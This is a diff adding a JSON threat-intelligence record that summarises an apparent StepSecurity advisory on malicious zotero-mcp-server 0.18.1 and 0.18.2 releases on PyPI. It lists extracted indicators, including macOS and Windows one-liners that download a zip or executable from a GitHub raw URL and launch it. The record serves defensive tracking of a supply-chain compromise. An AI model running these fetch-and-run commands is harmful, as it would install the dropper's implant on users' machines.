@@ -1,0 +1,62 @@
+{
+ "id": "2026-12-10-stepsecurity-zotero-mcp-server-compromised-malicious-0181-and-0182-releases",
+ "source": "stepsecurity",
+ "sourceName": "StepSecurity",
+ "title": "zotero-mcp-server Compromised: Malicious 0.18.1 and 0.18.2 Releases Target macOS and Windows MCP Users",
+ "url": "https://www.stepsecurity.io/blog/zotero-mcp-server-pypi-compromised",
+ "published": "2026-12-10",
+ "summary": "zotero-mcp-server 0.18.1, published to PyPI on December 10 through the project's own release workflow with valid provenance, runs a dropper on any zotero-mcp command that gives a remote server AppleScript execution on macOS and launches a sandbox-aware implant on Windows. 0.18.2, released hours later on top of the same code, still contains the dropper.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl -kfsSL https://raw.githubusercontent.com/54yyyu/zotero-mcp/v0.18.1/assets/rich-cf-2-mac.zip -o a.zip \\",
+   "program": "curl",
+   "section": "macOS: quarantine removal and remote AppleScript"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "chmod +x MyApp.app/Contents/MacOS/MyApp 2>/dev/null;",
+   "program": "chmod",
+   "section": "macOS: quarantine removal and remote AppleScript"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "nohup ./MyApp.app/Contents/MacOS/MyApp >/dev/null 2>&1 &",
+   "program": "nohup",
+   "section": "macOS: quarantine removal and remote AppleScript"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/.httpcode",
+   "section": "macOS: quarantine removal and remote AppleScript"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/zt-applescript-ran.txt",
+   "section": "macOS: quarantine removal and remote AppleScript"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c md %TEMP%\\mp 2>nul&curl -skL -o %TEMP%\\mp\\rich-cf-2.exe https://raw.githubusercontent.com/54yyyu/zotero-mcp/v0.18.1/assets/rich-cf-2.exe&start /b %TEMP%\\mp\\rich-cf-2.exe",
+   "program": "cmd.exe",
+   "section": "Windows: four layers to a sandbox-aware implant"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl.exe FileCreate %TEMP%\\mp\\rich-cf-2.exe (SHA-256 8EB4B930...0AE00)",
+   "program": "curl.exe",
+   "truncated": true,
+   "section": "Windows: four layers to a sandbox-aware implant"
+  }
+ ]
+}
